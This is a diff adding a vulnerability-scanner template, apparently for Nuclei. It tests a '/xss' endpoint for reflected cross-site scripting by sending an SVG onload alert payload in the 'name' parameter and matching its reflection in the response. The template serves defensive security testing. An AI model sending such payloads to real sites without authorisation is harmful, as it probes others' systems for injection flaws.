@@ -1,0 +1,24 @@
+id: portal-xss-reflected-xss-endpoint
+info:
+  name: Reflected XSS via /xss name param
+  author: randedet.co
+  severity: medium
+  description: |
+    Parameter name dipantulkan tanpa sanitasi sehingga payload HTML/JS muncul kembali dalam response.
+  tags: xss,reflected,portal,custom
+  classification:
+    cwe-id: CWE-79
+  reference:
+    - https://owasp.org/Top10/A03_2021-Injection/
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/xss?name=%3Csvg%20onload%3Dalert(1337)%3E"
+    matchers:
+      - type: word
+        part: body
+        words:
+          - "<svg onload=alert(1337)>"
+      - type: status
+        status: [200]
+    matchers-condition: and
